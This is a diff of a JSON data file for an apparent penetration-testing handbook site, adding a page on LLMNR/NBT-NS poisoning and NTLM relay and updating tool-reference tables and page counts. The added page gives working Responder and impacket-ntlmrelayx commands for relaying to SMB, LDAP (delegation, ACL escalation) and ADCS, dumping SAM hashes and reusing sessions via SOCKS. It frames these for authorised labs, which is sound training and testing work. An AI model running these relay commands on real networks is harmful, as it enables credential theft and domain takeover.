+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo cp /etc/responder/Responder.conf /etc/responder/Responder.conf.bak\nsudo sed -i 's/^SMB = On/SMB = Off/; s/^HTTP = On/HTTP = Off/' /etc/responder/Responder.conf\ngrep -E '^(SMB|HTTP) =' /etc/responder/Responder.conf"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`SMB = Off` and `HTTP = Off`. Responder keeps poisoning LLMNR/NBT-NS/mDNS but stops terminating SMB and HTTP, so those connections pass to the relay listener.",
+        "decision": "both servers are off → Step 04. They stay on → Responder will capture the hash itself and the relay receives nothing.",
+        "next": "Step 04.",
+        "mistake": "running Responder with its SMB server enabled, then starting `ntlmrelayx` on the same port. The relay never sees a connection and the captured hash is useless for relay.",
+        "evidence": "the edited config and the two `Off` lines."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ntlm",
+       "tags": [
+        "ntlm"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ntlm-relay-poison-and-relay",
+     "title": "Poison and relay",
+     "rawTitle": "Poison and relay",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "ntlm-relay-04",
+       "n": "04",
+       "title": "Start the relay listener first",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "impacket-ntlmrelayx -tf relay-targets.txt -smb2support -of /tmp/relay-loot"
+        },
+        {
+         "lang": "bash",
+         "code": "# optional: keep relayed sessions usable through a SOCKS proxy instead of dumping at once\nimpacket-ntlmrelayx -tf relay-targets.txt -smb2support -socks -socksport <SOCKS_PORT>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the listener reporting `Servers started` and the target list, then `Authenticating connection` when a victim arrives.",
+        "decision": "a victim arrives and the relay shows `SUCCEED` → the captured identity has admin on the target (Step 05). It shows `STATUS_LOGON_FAILURE` → the account is not local admin there; remove that target and re-run.",
+        "next": "Step 05.",
+        "mistake": "poisoning before the relay listener is up. The authentication attempt is short-lived; a missed connection is gone.",
+        "evidence": "the relay log for the successful connection, and the output directory it wrote."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ntlm",
+       "tags": [
+        "ntlm"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ntlm-relay-05",
+       "n": "05",
+       "title": "Poison and relay to SMB",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo responder -I <INTERFACE> -wv"
+        },
+        {
+         "lang": "bash",
+         "code": "# in the relay log, each success writes SAM/LSA output\nls -la /tmp/relay-loot\nimpacket-secretsdump -sam /tmp/relay-loot/<TARGET_HOST>.sam -system /tmp/relay-loot/<TARGET_HOST>.system LOCAL"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a `SUCCEED` line naming the victim account, followed by SAM hashes or a service-created shell if you passed `-e`/`-c`.",
+        "decision": "local admin hashes recovered → pass-the-hash with Step 05 output. Relay succeeds but no admin rights → the account is unprivileged on that host; keep the session for enumeration with `-socks`.",
+        "next": "use the hash or the SOCKS session; then evidence capture.",
+        "mistake": "leaving poisoning running after the exercise. Stop Responder and the relay, and note the account you relayed.",
+        "evidence": "the relay success line, the recovered hash (redacted), and the host it belongs to."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ntlm",
+       "tags": [
+        "ntlm"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ntlm-relay-06",
+       "n": "06",
+       "title": "Relay to LDAP for delegation or ACL rights",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "impacket-ntlmrelayx -t ldap://<DOMAIN_CONTROLLER_IP> --delegate-access -smb2support\n# or grant your user rights on the relayed computer\nimpacket-ntlmrelayx -t ldap://<DOMAIN_CONTROLLER_IP> --escalate-user '<USERNAME>' -smb2support"
+        },
+        {
+         "lang": "bash",
+         "code": "sudo responder -I <INTERFACE> -wv"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`Delegation rights modified successfully` or `User <USERNAME> added to the target computer's ACL`, and a computer account created for RBCD.",
+        "decision": "delegation was granted → request a service ticket with `impacket-getST -spn cifs/<TARGET_HOST> -impersonate Administrator`. The LDAP bind is rejected → signing or channel binding is enforced; this path is closed.",
+        "next": "use the ticket or the ACL, then evidence capture.",
+        "mistake": "expecting `--delegate-access` to work on a user account. It relays a machine account and grants RBCD to the computer it came from.",
+        "evidence": "the LDAP modification output, and the ticket or ACL that resulted."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ntlm",
+       "tags": [
+        "ntlm"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ntlm-relay-07",
+       "n": "07",
+       "title": "Relay to HTTP and ADCS",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "impacket-ntlmrelayx -t http://<CA_HOSTNAME>/certsrv/certfnsh.asp --adcs --template DomainController -smb2support"
+        },
+        {
+         "lang": "bash",
+         "code": "sudo responder -I <INTERFACE> -wv"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a base64 certificate in the relay output after a machine account authenticates.",
+        "decision": "certificate issued → request a TGT with `impacket-getTGT` (PKINIT) and continue with the AD path. The CA rejects the template → try `Machine`, `User` or the template name you enumerated from the CA.",
+        "next": "use the certificate, then evidence capture.",
+        "mistake": "assuming HTTP relay needs no victim privileges. It needs a machine or user account that the CA will issue a certificate to for the requested template.",
+        "evidence": "the issued certificate (redacted) and the CA endpoint."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ntlm",
+       "tags": [
+        "ntlm"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ntlm-relay-08",
+       "n": "08",
+       "title": "Keep or use the relayed sessions",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# with -socks: list and use authenticated sessions\nimpacket-ntlmrelayx -tf relay-targets.txt -smb2support -socks -socksport <SOCKS_PORT>\nproxychains4 -q netexec smb <TARGET_IP> -u '' -p '' --shares"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a session listed in the SOCKS console and a successful authenticated command through `proxychains`.",
+        "decision": "the session works → enumerate with the victim's identity. It expires → relayed sessions are not renewable; re-poison and capture again.",
+        "next": "evidence capture and cleanup.",
+        "mistake": "building a long workflow on a SOCKS session that has already timed out. Test with one command first.",
+        "evidence": "the session entry, the command output and its timestamp."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ntlm",
+       "tags": [
+        "ntlm"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ntlm-relay-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Condition",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "SMB signing not required",
+         "Global relay (Step 05)",
+         "Relay to a DC"
+        ],
+        [
+         "LDAP signing not enforced",
+         "LDAP relay (Step 06)",
+         "Expect RBCD from a user account"
+        ],
+        [
+         "CA web enrollment reachable",
+         "HTTP/ADCS relay (Step 07)",
+         "Skip template enumeration"
+        ],
+        [
+         "No broadcast traffic",
+         "Try a coercion trigger",
+         "Keep poisoning a quiet segment"
+        ],
+        [
+         "Relay says logon failure",
+         "Victim is not admin there",
+         "Retry the same target"
+        ],
+        [
+         "Sessions needed later",
+         "`-socks` mode (Step 08)",
+         "Rely on a stale session"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ntlm-relay-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "No connections reach the relay",
+         "Responder still terminating SMB/HTTP",
+         "Set both servers to `Off` (Step 03)"
+        ],
+        [
+         "`STATUS_LOGON_FAILURE`",
+         "Victim lacks admin on target",
+         "Remove the target, re-run"
+        ],
+        [
+         "`signing is required`",
+         "SMB signing enforced",
+         "Walk `relay-targets.txt` for hosts without it"
+        ],
+        [
+         "LDAP bind rejected",
+         "Signing or channel binding",
+         "Try HTTP/ADCS instead"
+        ],
+        [
+         "Hash captured but relay fails",
+         "Responder handled SMB itself",
+         "Disable its SMB server"
+        ],
+        [
+         "Relay dies mid-run",
+         "Port conflict or duplicate listener",
+         "One relay, one poisoning process"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ntlm-relay-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The signing and LDAP policy output that made the relay possible.",
+        "The poisoned name and the victim account that authenticated.",
+        "The relay success line and the target it reached.",
+        "The resulting hash, ticket, certificate or ACL change (redacted).",
+        "Cleanup: Responder and relay stopped, machine account and ACL changes reverted."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ntlm-relay-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man responder`, `impacket-ntlmrelayx -h`, `man tcpdump`.",
+        "Microsoft: SMB signing and LDAP channel binding guidance.",
+        "MITRE ATT&CK T1557.001 — LLMNR/NBT-NS poisoning and SMB relay."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ntlm-relay-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `impacket`, `netexec`, `responder` and `nmap` help output. No target was contacted, so every step is **Documented**. Signing, channel binding and egress behaviour are environment dependent; Steps 05–08 are **Conditional** and only run on an authorised lab with clear scope."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 8,
+   "commandCount": 13
+  },
+  {
    "id": "tool-reference",
    "slug": "tool-reference",
    "title": "Tool Reference — Executables, Packages & Verification Status",
@@ -38246,7 +40128,7 @@
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "428"
+         "461"
         ]
        ]
       },
@@ -38388,7 +40270,7 @@
          "Kali / Linux",
          "user; root for -sS, -sU, -O and most NSE scripts",
          "Checked on 7.99. --script names must exist in /usr/share/nmap/scripts.",
-         "Exam Triage, Troubleshooting, Nmap, Vulnerability Assessment, FTP, SSH, SMB, DNS, NFS, SMTP, SNMP, Databases, RDP, WinRM, IPMI, TFTP, POP3 & IMAP, Oracle TNS, Rsync, r-services, VNC & X11, HTTP & HTTPS, Common Web Applications, Payloads & Web Shells, Active Directory, Tunneling & Pivoting"
+         "Exam Triage, Troubleshooting, Nmap, Vulnerability Assessment, FTP, SSH, SMB, DNS, NFS, SMTP, SNMP, Databases, RDP, WinRM, IPMI, TFTP, POP3 & IMAP, Oracle TNS, Rsync, r-services, VNC & X11, WebDAV, HTTP & HTTPS, Common Web Applications, Payloads & Web Shells, Active Directory, Tunneling & Pivoting, LLMNR, NBT-NS and NTLM Relay"
         ],
         [
          "**Node.js**",
@@ -38514,7 +40396,7 @@
          "Kali / Linux",
          "root (or CAP_NET_RAW)",
          "Use -w to capture and read it back with -r; filtering on the interface you actually route through (tun0) avoids empty captures.",
-         "Troubleshooting, Credential Hunting"
+         "Troubleshooting, Credential Hunting, LLMNR, NBT-NS and NTLM Relay"
         ],
         [
          "**telnet**",
@@ -38580,7 +40462,7 @@
          "Kali / Linux",
          "user; root for psexec, smbserver and ntlmrelayx (ports 445/80)",
          "Kali and Debian install impacket-<module> wrappers; a source checkout or upstream pip install gives <module>.py. The arguments are identical.",
-         "Exam Triage, NFS, Databases, RDP, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, AD Trusts, Windows Privilege Escalation"
+         "Exam Triage, NFS, Databases, RDP, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, AD Trusts, Windows Privilege Escalation, LLMNR, NBT-NS and NTLM Relay"
         ],
         [
          "**NetExec**",
@@ -38589,7 +40471,7 @@
          "Kali / Linux",
          "user; admin on the target for Pwn3d!",
          "Checked on 1.5.1. CrackMapExec (cme) is deprecated but still installs and takes the same arguments; prefer nxc.",
-         "Exam Triage, SMB, NFS, SNMP, WinRM, POP3 & IMAP, Login Brute Forcing, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, AD Trusts, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting, Credential Hunting"
+         "Exam Triage, SMB, NFS, SNMP, WinRM, POP3 & IMAP, Login Brute Forcing, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, AD Trusts, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting, Credential Hunting, LLMNR, NBT-NS and NTLM Relay"
         ],
         [
          "**rpcclient**",
@@ -38700,7 +40582,7 @@
          "Kali / Linux",
          "user",
          "AD answers LDAP on 389/636/3268; use -x for simple bind.",
-         "Active Directory, AD Trusts"
+         "Active Directory, AD Trusts, LLMNR, NBT-NS and NTLM Relay"
         ],
         [
          "**Neo4j**",
@@ -38793,7 +40675,7 @@
          "Kali / Linux",
          "user",
          "No default timeout: add --max-time on anything that can hang. -I is HEAD and behaves differently from a GET.",
-         "Exam Triage, Troubleshooting, Directory & Virtual Host Enumeration, OSINT & External Footprinting, Vulnerability Assessment, FTP, DNS, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, File Upload, IDOR, XXE, Common Web Applications, Security Filters & HTTP Verb Tampering, Login Brute Forcing, Web Proxies, Shells & File Transfer, File Transfer, Tunneling & Pivoting, Credential Hunting"
+         "Exam Triage, Troubleshooting, Directory & Virtual Host Enumeration, OSINT & External Footprinting, Vulnerability Assessment, FTP, DNS, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, WebDAV, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, Server-Side Template Injection, File Upload, IDOR, XXE, Common Web Applications, Security Filters & HTTP Verb Tampering, Mass Assignment, Login Brute Forcing, Web Proxies, Shells & File Transfer, File Transfer, Bleeding Edge Vulnerabilities, Tunneling & Pivoting, Credential Hunting"
         ],
         [
          "**feroxbuster**",
@@ -39021,7 +40903,7 @@
          "Kali / Linux",
          "root for raw sockets and the rogue servers",
          "Must listen on the same broadcast domain as the victims; LLMNR/NBT-NS poisoning is noisy and needs written scope.",
-         "Passwords & Hashes"
+         "Passwords & Hashes, LLMNR, NBT-NS and NTLM Relay"
         ],
         [
          "**SharpChrome**",
@@ -39249,7 +41131,7 @@
          "Kali / Linux",
          "user",
          "TCP only. Check /etc/proxychains4.conf (not proxychains.conf on Kali) for the socks line.",
-         "Exam Triage, Troubleshooting, Nmap, Tunneling & Pivoting"
+         "Exam Triage, Troubleshooting, Nmap, Tunneling & Pivoting, LLMNR, NBT-NS and NTLM Relay"
         ],
         [
          "**Python 3**",
@@ -39258,7 +41140,7 @@
          "Kali / Linux",
          "user",
          "python3 -m http.server is the transfer server; the pty module gives a stable shell.",
-         "SMTP, RDP, Cross-Site Scripting, File Inclusion, Command Injection, XXE, Payloads & Web Shells, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Pass the Ticket & Pass the Certificate, Linux Privilege Escalation, Tunneling & Pivoting, Credential Hunting, Password Managers"
+         "SMTP, RDP, Cross-Site Scripting, File Inclusion, Command Injection, Server-Side Template Injection, File Upload, XXE, Exploit Research & Payload Handling, Payloads & Web Shells, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Pass the Ticket & Pass the Certificate, Linux Privilege Escalation, Tunneling & Pivoting, Credential Hunting, Password Managers"
         ],
         [
          "**rlwrap**",
@@ -39303,7 +41185,7 @@
          "Kali / Linux",
          "user",
          "Local copy of Exploit-DB; searchsploit -u updates it. Paths in old exploits are usually wrong for your target.",
-         "Exam Triage, FTP, SMTP, Common Web Applications, Exploit Research & Payload Handling, Metasploit Framework, Linux Privilege Escalation, Windows Privilege Escalation"
+         "Exam Triage, FTP, SMTP, File Upload, Common Web Applications, Exploit Research & Payload Handling, Metasploit Framework, Linux Privilege Escalation, Windows Privilege Escalation"
         ],
         [
          "**socat**",
@@ -39850,6 +41732,22 @@
    "label": "Filter Bypass"
   },
   {
+   "id": "ssti",
+   "label": "SSTI"
+  },
+  {
+   "id": "massassign",
+   "label": "Mass Assignment"
+  },
+  {
+   "id": "webdav",
+   "label": "WebDAV"
+  },
+  {
+   "id": "ntlm",
+   "label": "NTLM Relay"
+  },
+  {
    "id": "bruteforce",
    "label": "Login Brute Force"
   },
@@ -39981,9 +41879,9 @@
    "icon": "📡",
    "order": 30,
    "description": "One page per service: detect it, try anonymous access, enumerate it, exploit the misconfiguration and record the result.",
-   "pageCount": 18,
-   "stepCount": 160,
-   "commandCount": 183
+   "pageCount": 19,
+   "stepCount": 165,
+   "commandCount": 191
   },
   {
    "id": "web",
@@ -39991,9 +41889,9 @@
    "icon": "🕸️",
    "order": 40,
    "description": "The web surface in the order you meet it: directories, logins, injection, file handling and the app that is already installed.",
-   "pageCount": 12,
-   "stepCount": 93,
-   "commandCount": 99
+   "pageCount": 14,
+   "stepCount": 108,
+   "commandCount": 122
   },
   {
    "id": "exploitation",
@@ -40002,8 +41900,8 @@
    "order": 50,
    "description": "Turn a vulnerability into a shell: research, frameworks, payloads and getting files onto the target.",
    "pageCount": 5,
-   "stepCount": 50,
-   "commandCount": 60
+   "stepCount": 53,
+   "commandCount": 65
   },
   {
    "id": "ad",
@@ -40012,8 +41910,8 @@
    "order": 60,
    "description": "Domain enumeration, BloodHound, delegation, ACLs and the paths that lead from a user account to Domain Admin.",
    "pageCount": 6,
-   "stepCount": 102,
-   "commandCount": 117
+   "stepCount": 104,
+   "commandCount": 121
   },
   {
    "id": "privesc",
@@ -40023,7 +41921,7 @@
    "description": "Local escalation on Linux and Windows: identity, services, credentials, kernel exposure and the proof you need.",
    "pageCount": 2,
    "stepCount": 112,
-   "commandCount": 147
+   "commandCount": 148
   },
   {
    "id": "tradecraft",
@@ -40031,9 +41929,9 @@
    "icon": "🚇",
    "order": 80,
    "description": "Reuse what you find and move through the network: hashes, passwords, tunnels, port forwards and SOCKS.",
-   "pageCount": 5,
-   "stepCount": 110,
-   "commandCount": 135
+   "pageCount": 6,
+   "stepCount": 118,
+   "commandCount": 148
   },
   {
    "id": "reference",
